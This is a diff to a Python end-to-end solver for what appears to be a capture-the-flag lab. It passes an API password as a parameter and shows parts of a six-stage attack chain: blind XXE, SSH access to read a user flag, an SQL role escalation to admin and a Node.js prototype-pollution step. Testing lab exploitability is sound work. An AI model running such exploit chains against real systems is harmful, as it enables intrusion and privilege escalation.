@@ -325,7 +325,7 @@ def get_victor_ssh(key_path: str, session_id: str) -> None:
     check(user_flag == EXPECTED_USER, "Victor reads the fixed User Flag")
 
 
-def exploit_node_prototype_pollution(key_path: str, api_user: str) -> None:
+def exploit_node_prototype_pollution(key_path: str, api_user: str, api_password: str) -> None:
     sql = "UPDATE users SET role='admin' WHERE username='" + api_user + "'"
     remote = (
         "MYSQL_PWD=" + shlex.quote(DB_PASSWORD)
@@ -358,7 +358,7 @@ def exploit_node_prototype_pollution(key_path: str, api_user: str) -> None:
 
         login = requests.post(api + "/auth/login", json={
             "username": api_user,
-            "password": API_PASSWORD
+            "password": api_password
         }, timeout=10)
         jwt_token = login.json().get("Header", {}).get("x-access-token", "")
         check(login.status_code == 200 and jwt_token.count(".") == 2,
@@ -418,7 +418,7 @@ def main() -> None:
         account = register_main_user()
         role_token = get_role_token()
         promote_collect_account(account, role_token)
-        api_user, API_PASSWORD = register_internal_api_user(account)
+        api_user, api_password = register_internal_api_user(account)
 
         print("[2/6] Blind XXE and source disclosure", flush=True)
         trigger_xxe(account, server)
@@ -431,7 +431,7 @@ def main() -> None:
         get_victor_ssh(key_path, session_id)
 
         print("[5/6] Node.js prototype pollution", flush=True)
-        exploit_node_prototype_pollution(key_path, api_user)
+        exploit_node_prototype_pollution(key_path, api_user, api_password)
 
         print("[6/6] Full-chain acceptance", flush=True)
         print("Pollution complete player-path E2E: PASS", flush=True)
